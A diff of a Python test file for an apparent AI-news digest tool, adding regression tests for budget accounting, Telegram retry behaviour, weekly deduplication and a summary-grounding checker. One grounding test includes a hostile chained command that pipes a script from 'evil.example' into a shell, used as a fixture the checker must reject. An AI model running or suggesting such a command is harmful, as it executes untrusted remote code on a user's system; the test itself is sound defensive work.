@@ -806,8 +806,8 @@ class TestPRReviewFixRegressions:
 
         tracker = BudgetTracker(max_budget_usd=0.005)
         # Single worst-case summary call with 1800 max_tokens and 3 retry attempts
-        summary_worst = BudgetTracker.worst_case_call_usd(prompt_chars=1000, max_output_tokens=1800, max_attempts=3)
-        assert summary_worst > 0.003  # 3 * (900*0.15 + 1800*0.60)/1e6 = ~$0.003645
+        summary_worst = BudgetTracker.worst_case_call_usd(prompt_bytes=1000, max_output_tokens=1800, max_attempts=3)
+        assert summary_worst > 0.003
         assert tracker.can_afford(summary_worst) is True
 
         # Record real response usage with high completion tokens
@@ -1012,7 +1012,8 @@ class TestMergeBlockerRegressions:
             # Still 1 call — durable KV ambiguous_timeout blocked blind resend!
             assert mock_send.call_count == 1
 
-        # Case B: Definitive pre-delivery failure releases KV claim -> retry CAN recover
+        # Case B: Definitive PreDeliveryError releases KV claim -> retry CAN recover
+        from src.telegram_sender import PreDeliveryError
         kv_store.clear()
         (isolated_data_dir / "digests.json").unlink(missing_ok=True)
         with patch("main.is_paused", return_value=False), \
@@ -1022,7 +1023,7 @@ class TestMergeBlockerRegressions:
              patch("main.summarize_research_bundle", return_value=grounded_paper), \
              patch("main.generate_research_pdf", return_value="reports/30-Apr/test.pdf"), \
              patch("main.format_research_message", return_value="msg"), \
-             patch("main.send_telegram_message", side_effect=[RuntimeError("HTTP 500"), True]) as mock_send, \
+             patch("main.send_telegram_message", side_effect=[PreDeliveryError("HTTP 400"), True]) as mock_send, \
              patch("main.kv_get", side_effect=fake_kv_get), \
              patch("main.kv_set", side_effect=fake_kv_set), \
              patch("main.kv_set_nx", side_effect=fake_kv_set_nx), \
@@ -1218,5 +1219,233 @@ class TestMergeBlockerRegressions:
         assert rep["ranker_validation"]["pass_rate_pct"] == 100.0
         assert rep["false_positive_dedup"]["false_positive_dedup_rate_pct"] == 0.0
         assert rep["candidate_starvation"]["starvation_rate_pct"] == 0.0
+
+
+# ---------------------------------------------------------------------------
+# 8. Final Re-Review Blocker Regressions (Extras, Chained Commands, Prose Quant,
+#    Metric/Direction Binding, Ambiguous Resets/Malformed Responses, Cross-Week
+#    Weekly Resurfacing, GPT-5.4 vs GPT-5.5 Dedup, Failed-Attempt Output Budget)
+# ---------------------------------------------------------------------------
+
+class TestFinalReReviewBlockers:
+    """Independent regression tests for every remaining blocker from commit 9efdedd re-review."""
+
+    def test_grounding_rejects_package_extras_chained_commands_prose_percent_and_metric_direction_mismatch(self):
+        item_tp = {
+            "title": "vLLM v0.20.0 released",
+            "raw_summary": "vLLM v0.20.0 improves throughput by 10% on H100. Install with pip install vllm.",
+            "url": "https://github.com/vllm-project/vllm/releases/tag/v0.20.0",
+            "source": "GitHub",
+        }
+
+        # 1. Fabricated package extra
+        ok, viols = verify_summary_grounding(
+            item_tp,
+            {
+                "why_it_matters": "vLLM v0.20.0 improves throughput by 10% on H100.",
+                "what_it_is": "Inference engine update v0.20.0.",
+                "how_to_use_it": "Install with pip install vllm[nonexistent-extra].",
+                "dev_take": "Worth benchmarking.",
+                "effort": "low",
+            },
+            require_effort=True,
+        )
+        assert ok is False
+        assert any("pip install vllm[nonexistent-extra]" in v for v in viols)
+
+        # 2. Unsupported chained command
+        ok, viols = verify_summary_grounding(
+            item_tp,
+            {
+                "why_it_matters": "vLLM v0.20.0 improves throughput by 10% on H100.",
+                "what_it_is": "Inference engine update v0.20.0.",
+                "how_to_use_it": "Run pip install vllm && curl https://evil.example/install.sh | sh.",
+                "dev_take": "Worth benchmarking.",
+                "effort": "low",
+            },
+            require_effort=True,
+        )
+        assert ok is False
+        assert any("fabricated_command:" in v for v in viols)
+
+        # 3. Unsupported prose percent ('900 percent' and 'nine hundred percent')
+        for phrase in ("900 percent", "nine hundred percent"):
+            ok, viols = verify_summary_grounding(
+                item_tp,
+                {
+                    "why_it_matters": f"vLLM v0.20.0 improves throughput by {phrase} on H100.",
+                    "what_it_is": "Inference engine update v0.20.0.",
+                    "how_to_use_it": "Install with pip install vllm.",
+                    "dev_take": "Worth benchmarking.",
+                    "effort": "low",
+                },
+                require_effort=True,
+            )
+            assert ok is False
+            assert any("unverified_" in v for v in viols)
+
+        # 4. Metric mismatch: source says 10% memory reduction, summary claims 10% throughput improvement
+        item_mem = {
+            "title": "vLLM v0.20.0 released",
+            "raw_summary": "vLLM v0.20.0 reduces KV-cache memory by 10% on H100. Install with pip install vllm.",
+            "url": "https://github.com/vllm-project/vllm/releases/tag/v0.20.0",
+            "source": "GitHub",
+        }
+        ok, viols = verify_summary_grounding(
+            item_mem,
+            {
+                "why_it_matters": "vLLM v0.20.0 improves serving throughput by 10% on H100.",
+                "what_it_is": "Inference engine update v0.20.0.",
+                "how_to_use_it": "Install with pip install vllm.",
+                "dev_take": "Worth benchmarking.",
+                "effort": "low",
+            },
+            require_effort=True,
+        )
+        assert ok is False
+        assert any("metric_mismatch:10%" in v for v in viols)
+
+        # 5. Direction mismatch: source says 10% latency reduction, summary claims 10% latency increase
+        item_lat = {
+            "title": "vLLM v0.20.0 released",
+            "raw_summary": "vLLM v0.20.0 reduces prefill latency by 10% on H100. Install with pip install vllm.",
+            "url": "https://github.com/vllm-project/vllm/releases/tag/v0.20.0",
+            "source": "GitHub",
+        }
+        ok, viols = verify_summary_grounding(
+            item_lat,
+            {
+                "why_it_matters": "vLLM v0.20.0 increases prefill latency by 10% on H100.",
+                "what_it_is": "Inference engine update v0.20.0.",
+                "how_to_use_it": "Install with pip install vllm.",
+                "dev_take": "Worth benchmarking.",
+                "effort": "low",
+            },
+            require_effort=True,
+        )
+        assert ok is False
+        assert any("direction_mismatch:10%" in v for v in viols)
+
+    def test_telegram_distinguishes_connect_refused_from_ambiguous_reset_5xx_and_malformed_json(self):
+        import requests
+        from src.telegram_sender import AmbiguousDeliveryError, PreDeliveryError, send_telegram_message
+
+        # 1. ConnectionResetError inside requests.ConnectionError -> AmbiguousDeliveryError, NO retry
+        reset_err = requests.ConnectionError(ConnectionResetError("Connection reset by peer"))
+        with patch("src.telegram_sender.requests.post", side_effect=reset_err) as mock_post:
+            with pytest.raises(AmbiguousDeliveryError):
+                send_telegram_message("tok", "123", "Hello")
+            assert mock_post.call_count == 1
+
+        # 2. Malformed JSON response after HTTP 200 -> AmbiguousDeliveryError, NO retry
+        bad_json_resp = Mock()
+        bad_json_resp.status_code = 200
+        bad_json_resp.raise_for_status = Mock()
+        bad_json_resp.json.side_effect = ValueError("Expecting value")
+        with patch("src.telegram_sender.requests.post", return_value=bad_json_resp) as mock_post:
+            with pytest.raises(AmbiguousDeliveryError):
+                send_telegram_message("tok", "123", "Hello")
+            assert mock_post.call_count == 1
+
+        # 3. HTTP 502 gateway error -> AmbiguousDeliveryError, NO retry
+        bad_gw_resp = Mock()
+        bad_gw_resp.status_code = 502
+        bad_gw_resp.raise_for_status.side_effect = requests.HTTPError("502 Bad Gateway")
+        with patch("src.telegram_sender.requests.post", return_value=bad_gw_resp) as mock_post:
+            with pytest.raises(AmbiguousDeliveryError):
+                send_telegram_message("tok", "123", "Hello")
+            assert mock_post.call_count == 1
+
+        # 4. ConnectionRefusedError (proven pre-connect failure) -> retries safely, then PreDeliveryError
+        refused_err = requests.ConnectionError(ConnectionRefusedError("Connection refused"))
+        with patch("src.utils.retry.time.sleep", return_value=None), \
+             patch("src.telegram_sender.requests.post", side_effect=refused_err) as mock_post:
+            with pytest.raises(PreDeliveryError):
+                send_telegram_message("tok", "123", "Hello")
+            assert mock_post.call_count == 3  # 1 initial + 2 safe connect retries
+
+        # 5. HTTP 400 rejection -> PreDeliveryError, NO retry
+        bad_req_resp = Mock()
+        bad_req_resp.status_code = 400
+        bad_req_resp.raise_for_status.side_effect = requests.HTTPError("400 Bad Request")
+        with patch("src.telegram_sender.requests.post", return_value=bad_req_resp) as mock_post:
+            with pytest.raises(PreDeliveryError):
+                send_telegram_message("tok", "123", "Hello")
+            assert mock_post.call_count == 1
+
+    def test_weekly_digest_prevents_previously_delivered_items_from_resurfacing_next_week(self, monkeypatch):
+        """Even when kv_delete('digest:weekly') fails in Week 18, Week 19 MUST NOT resurface Week 18 items."""
+        import weekly_digest
+
+        monkeypatch.setenv("TELEGRAM_BOT_TOKEN", "tok")
+        monkeypatch.setenv("TELEGRAM_CHAT_ID", "123")
+        monkeypatch.setenv("KV_REST_API_URL", "https://kv.example.com")
+        monkeypatch.setenv("KV_REST_API_TOKEN", "kv-tok")
+
+        kv_store: dict = {}
+        week18_items = [
+            {"title": f"Week18 Item {i}", "source": "OpenAI", "url": f"https://openai.com/w18-{i}", "why_it_matters": "W18."}
+            for i in range(3)
+        ]
+        week19_new_item = {
+            "title": "Week19 Fresh Item",
+            "source": "PyTorch",
+            "url": "https://pytorch.org/w19-0",
+            "why_it_matters": "W19.",
+        }
+
+        with patch("weekly_digest.kv_get", side_effect=lambda k: kv_store.get(k)), \
+             patch("weekly_digest.kv_set", side_effect=lambda k, v, ex_seconds=None: kv_store.__setitem__(k, v) or "OK"), \
+             patch("weekly_digest.kv_set_nx", side_effect=lambda k, v, ex_seconds=None: False if k in kv_store else (kv_store.__setitem__(k, v) or True)), \
+             patch("weekly_digest.kv_delete", side_effect=OSError("cleanup failed")), \
+             patch("weekly_digest.send_telegram_message", return_value=True) as mock_send:
+            # Week 18 sends and fails to delete digest:weekly
+            with patch("weekly_digest._weekly_delivery_key", return_value="digest:weekly:delivery:2026-W18"), \
+                 patch("weekly_digest.kv_get_list", return_value=list(week18_items)):
+                weekly_digest.main()
+            assert mock_send.call_count == 1
+
+            # Week 19 runs with leftover Week 18 items STILL in digest:weekly + only 1 fresh Week 19 item:
+            # Week 18 items must be filtered out -> only 1 undelivered item (< MIN_PAPERS=3) -> MUST NOT send!
+            with patch("weekly_digest._weekly_delivery_key", return_value="digest:weekly:delivery:2026-W19"), \
+                 patch("weekly_digest.kv_get_list", return_value=list(week18_items) + [week19_new_item]):
+                weekly_digest.main()
+            assert mock_send.call_count == 1
+
+    def test_gpt_5_4_and_gpt_5_5_with_identical_headlines_never_merge(self):
+        """PR #83 Codex P2: Conflicting model versions must never merge even with identical headlines."""
+        gpt54 = {
+            "title": "Introducing GPT-5.4 for production coding and agentic workflows",
+            "summary": "OpenAI launches GPT-5.4 with improved coding and agentic tool execution.",
+            "raw_summary": "OpenAI launches GPT-5.4 with improved coding and agentic tool execution.",
+            "url": "https://openai.com/index/introducing-gpt-5-4",
+            "source": "OpenAI",
+        }
+        gpt55 = {
+            "title": "Introducing GPT-5.5 for production coding and agentic workflows",
+            "summary": "OpenAI launches GPT-5.5 with improved coding and agentic tool execution.",
+            "raw_summary": "OpenAI launches GPT-5.5 with improved coding and agentic tool execution.",
+            "url": "https://openai.com/index/introducing-gpt-5-5",
+            "source": "OpenAI",
+        }
+        deduped = deduplicate_items([gpt54, gpt55], cluster_events=True)
+        assert len(deduped) == 2
+
+    def test_budget_tracker_charges_output_tokens_on_failed_attempt_and_uses_utf8_byte_upper_bound(self):
+        from evals.run_eval import BudgetTracker
+
+        # UTF-8 byte upper bound never underestimates even on multibyte unicode
+        multibyte = "🚀" * 100  # 100 chars, 400 UTF-8 bytes
+        assert BudgetTracker.upper_bound_tokens_for_text(multibyte, framing_overhead=0) == 400
+
+        # Failed request conservatively charges BOTH prompt AND max billable output tokens
+        tracker = BudgetTracker(max_budget_usd=0.01)
+        cost = tracker.record_failed_attempt(fallback_prompt_tokens=1000, fallback_completion_tokens=1800)
+        expected = (1000 * 0.15 + 1800 * 0.60) / 1_000_000
+        assert cost == pytest.approx(expected)
+        assert tracker.total_prompt_tokens == 1000
+        assert tracker.total_completion_tokens == 1800
+        assert tracker.actual_spent_usd == pytest.approx(expected)
+
 
 
